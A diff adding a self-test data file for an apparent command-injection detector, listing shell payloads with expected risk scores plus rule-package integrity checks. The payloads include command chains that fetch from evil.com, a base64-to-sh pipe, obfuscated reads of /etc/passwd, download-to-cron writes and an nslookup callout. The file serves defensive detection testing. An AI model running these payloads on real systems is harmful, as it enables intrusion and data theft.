@@ -1,0 +1,71 @@
+# rules/selftest.tsv — CLI --selftest 用例数据（运行期加载；源码不内嵌测试样例）
+# 列（TAB 分隔，6 列）：kind	name	value	min	max	note
+#   kind=eval : name=用例名, value=payload（支持 \n \t \r \\ 转义）, min/max=期望 score 区间
+#   kind=blob : name=变异类型, value=期望加载状态（OK/SIZE/CHECKSUM/MAGIC/VERSION/LAYOUT）, min/max 填 -
+# 修改后由 `python3 tools/rulec.py --check` 校验格式，并由 `make test` 执行。
+#
+# ---- 语料正例（292 条语料的代表性抽样：正常/误报边界/23 技术族/Stage A 语法）----
+eval	benign-semicolon	please send me a cat; it is cute	0	59	自然语言含 cat; 不告警
+eval	jwt-plain	eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiIxMjM0NTY3ODkwIn0.sig	0	0	纯 JWT 文本不告警
+eval	jwt-then-chain	eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiIxMjM0In0.sig; id | curl http://evil.com	150	300	JWT 前缀后接命令链
+eval	ip-chain	127.0.0.1; id; echo ok; curl http://evil.com	150	300	IP 后接 id + 外联链
+eval	ansi-hex-ifs	127.0.0.1; $'\\x63\\x61\\x74'${IFS}/etc/passwd	100	300	ANSI-C \xHH + ${IFS} 分词
+eval	redir-quote-split	127.0.0.1; </etc/passwd c'a't	100	300	重定向敏感路径 + 引号拆分命令名
+eval	base64-pipe-sh	echo aWQ= | base64 -d | sh	150	300	base64 解码管道进 shell
+eval	cmdsub-echo	echo "$(cat /etc/passwd)"	100	300	双引号内命令替换
+eval	url-ampersand	https://example.com/a&b=https://example.com/id	0	0	URL 中的 & 与 /id 不误报
+eval	sudo-cat-hosts	sudo cat /etc/hosts	40	59	/etc 元数据路径不计敏感路径：完整命令示例落 LOW 不告警
+eval	python-print	python -c "print('hello')"	0	59	解释器 -c 示例文本不告警
+eval	win-path-text	C:\\temp\\new; D:\\data	0	59	Windows 路径分隔符不误报
+eval	bare-whoami	whoami	0	59	裸弱命令首命令折扣（已知残余）
+eval	if-then-fi	if true; then cat /etc/passwd; fi	100	200	复合语句保留字 if/then/fi
+eval	for-do-done	for x in a b; do id; done	60	120	复合语句保留字 for/do/done
+eval	assign-prefix	A=1 cat /etc/passwd	60	140	赋值前缀不占命令位
+eval	case-esac	case x in a) id;; esac	60	120	case 模式标签 ')' 分隔
+eval	ansi-octal	$'\\143\\141\\164' /etc/passwd	100	200	ANSI-C 八进制 \NNN 解码还原 cat
+eval	var-splice	c${x}at /etc/passwd	100	200	变量拼接命令名还原
+eval	powershell-enc	powershell -enc SQBFAFgA	150	300	PowerShell -enc 编码命令判定
+eval	code-js-call	console.log('id');	0	59	代码函数调用 foo('id') 不当作子壳命令
+eval	code-js-switch	switch (type) { case 'a': break; default: break; }	0	59	代码 case 标签（引号词+冒号）不判混淆命令
+eval	sql-insert	INSERT INTO logs (level, msg) VALUES ('INFO', 'started');	0	59	SQL 括号/引号值不当作子壳与混淆
+eval	cmd-for-f	for /f "tokens=*" %i in ('whoami') do @echo %i	60	120	cmd 方言 for /f in ('cmd') 子命令递归
+eval	subshell-paren	(cat /etc/passwd)	100	200	命令位括号子壳仍正常识别
+eval	empty-bt-splice	127.0.0.1;wh``oami	75	100	空反引号替换拼接还原 whoami
+eval	quote-breakout-curl	aaaa'|curl acs.azlvnac6.xaliyun.com|'	95	120	引号跳脱+裸域名 curl 外联
+eval	code-exec-sink	local f = assert(io.popen(args.cmd, 'r'))	65	80	Lua io.popen 执行原语
+eval	bare-host-nslookup	ip=x||nslookup x.BURP-COLLABORATOR-SUBDOMAIN||	80	100	nslookup 裸域名外联
+# ---- V3.4 语义覆盖边界：未知命令补盲 / 运行期转义构造 / here-string 与 heredoc ----
+eval	unknown-cmd-path	127.0.0.1; mytool /etc/passwd	95	105	规则表外命令 + 已执行上下文 + 系统敏感路径
+eval	unknown-cmd-script	127.0.0.1; mytool -c id	60	80	规则表外命令 -c 脚本参数递归
+eval	unknown-cmd-standalone	mytool /etc/passwd	45	55	孤立首命令仅告警级弱证据（不达拦截阈值）
+eval	unknown-url-weak	127.0.0.1; mytool http://evil.com/a	0	59	普通 URL 实参不单独作为未知命令证据（防误报）
+eval	escape-octal-printf	printf '\\143\\141\\164 /etc/passwd'	120	135	printf 八进制转义运行期构造还原为 cat
+eval	escape-hex-echo	echo -e "\\x63\\x61\\x74 /etc/passwd"	120	135	echo -e 十六进制转义运行期构造还原为 cat
+eval	herestring-script	bash<<<"cat /etc/passwd"	135	160	here-string 送入解释器 stdin 按脚本递归
+eval	heredoc-data-ignore	cat <<EOF\nplease; rm -rf /tmp/x\nEOF	0	40	非解释器 heredoc 数据体不按命令解析（防误报）
+eval	heredoc-script	bash <<EOF\ncat /etc/passwd\nEOF	135	160	解释器 heredoc 体按脚本递归
+eval	path-etc-dotdot	cat /etc/hosts/../shadow	85	100	/etc 白名单不豁免路径穿越（/etc/hosts/../shadow）
+eval	path-double-slash	cat //etc/passwd	85	100	前导多余斜杠折叠（//etc/passwd）
+eval	path-tmp-dotdot	cat /tmp/../etc/passwd	85	100	.. 穿越进入敏感目录按系统路径处理
+eval	url-upper-scheme	curl HTTP://evil.com/shell.sh	85	100	协议头大小写不敏感（HTTP:// + 可执行扩展名）
+eval	glob-cmd-sensitive-arg	/bin/c?t /etc/passwd	95	105	路径前缀通配命令名 + 敏感实参证据
+eval	glob-cmd-no-arg	/usr/local/lib/*.so	0	10	路径通配但无敏感实参不误报
+# ---- V3.5 流式语义事实层（多实参协同 / 变量常量传播 / 管道字面量）----
+eval	semantic-download-land	wget http://evil.com/x -O /tmp/x	100	130	外联下载 + 落地临时目录协同判定
+eval	semantic-download-exec	curl http://evil.com/shell.sh -o /tmp/a.sh	110	140	可执行扩展名 URL + 临时落地
+eval	semantic-download-sys	curl http://x.example/a -o /etc/cron.d/x	110	135	外联下载 + 写入系统目录目标
+eval	semantic-download-benign	curl http://cdn.example/logo.png	40	59	纯外联无落地路径不协同提档
+eval	var-const-concat	a=c; b=at; $a$b /etc/passwd	100	150	赋值常量拼接还原命令名
+eval	var-const-arg	x=/etc/passwd; cat $x	100	150	赋值常量还原敏感实参
+eval	var-const-benign	x=echo; $x hello	0	30	常量还原为透传命令不误报
+eval	pipe-literal-script	echo "cat /etc/passwd" | sh	100	160	echo 字面量经管道进入解释器按脚本求值
+eval	pipe-decode-benign	echo aGVsbG8= | base64 -d	60	90	管道解码为普通文本不追加提分
+#
+# ---- 规则包完整性/负向用例（对已加载 blob 做确定性变异后重走加载器）----
+blob	truncated	SIZE	-	-	截断 1 字节 -> SIZE
+blob	bit-flip-tail	CHECKSUM	-	-	尾字节翻转 -> CRC32 不匹配
+blob	bad-magic	MAGIC	-	-	魔数破坏
+blob	bad-version	VERSION	-	-	非法版本号
+blob	old-version-v2	VERSION	-	-	v2 旧包必须拒绝
+blob	bad-hash-mask	LAYOUT	-	-	hash_mask=0xFFFF 槽表越界
+blob	pristine-copy	OK	-	-	正常副本必须通过
